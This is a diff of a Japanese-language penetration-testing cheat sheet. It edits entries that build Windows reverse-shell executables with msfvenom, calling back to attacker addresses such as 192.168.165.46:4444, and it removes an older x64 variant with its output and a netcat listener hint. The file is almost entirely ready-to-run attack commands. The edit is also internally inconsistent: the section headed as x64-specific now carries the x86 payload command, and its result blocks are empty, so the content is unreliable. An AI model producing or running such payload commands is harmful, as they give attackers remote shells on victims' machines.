@@ -91,7 +91,29 @@ Description:
 
 {none}
 
-# windows用のリバースシェル生成。待受け側はnc -lvpn 53
+# Windows 無難なx86のペイロード作成
+
+## Message
+
+どうしても、64bitのプロセスにインジェクションするなど特別な理由がない限り、x86を使用した方が無難。
+
+## Command
+
+```bash batch
+msfvenom -p windows/shell_reverse_tcp LHOST=192.168.165.46 LPORT=4444 -f exe -o shell.exe
+```
+
+## Result
+
+```bash stdout
+
+```
+
+## Tag
+
+x86,win,exe
+
+# Windows x64に特化下ペイロードの作成
 
 ## Message
 
@@ -100,21 +122,15 @@ Description:
 ## Command
 
 ```bash batch
-msfvenom -p windows/x64/shell_reverse_tcp lhost=192.168.128.175 lport=53 -f exe -o reverse.exe
+msfvenom -p windows/shell_reverse_tcp LHOST=192.168.165.46 LPORT=4444 -f exe -o shell.exe
 ```
 
 ## Result
 
 ```bash stdout
-[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
-[-] No arch selected, selecting arch: x64 from the payload
-No encoder specified, outputting raw payload
-Payload size: 460 bytes
-Final size of exe file: 7680 bytes
-Saved as: reverse.exe
+
 ```
 
 ## Tag
 
-{none}
-
+x64,win,exe
